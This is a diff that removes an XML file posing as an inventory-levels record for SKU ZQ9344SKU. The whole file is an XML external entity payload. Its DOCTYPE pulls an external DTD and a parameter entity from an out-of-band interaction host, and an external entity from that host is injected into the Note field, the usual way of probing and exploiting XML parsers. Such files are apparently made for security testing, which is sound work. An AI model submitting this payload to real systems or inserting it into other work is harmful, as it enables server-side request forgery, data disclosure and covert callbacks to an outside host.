@@ -1,8 +1,0 @@
-<?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE InventoryLevels SYSTEM "http://dtd.1iokrairs9ktkko8h90iypyriczf1wtwh.oast.fun/x.dtd" [
-<!ENTITY % p SYSTEM "http://param.1iokrairs9ktkko8h90iypyriczf1wtwh.oast.fun/p.dtd">
-%p;
-<!ENTITY q "106">
-<!ENTITY e SYSTEM "http://ent.1iokrairs9ktkko8h90iypyriczf1wtwh.oast.fun/e.txt">
-]>
-<InventoryLevels><Product><Sku>ZQ9344SKU</Sku><Quantity>&q;</Quantity><Note>&e;</Note></Product></InventoryLevels>
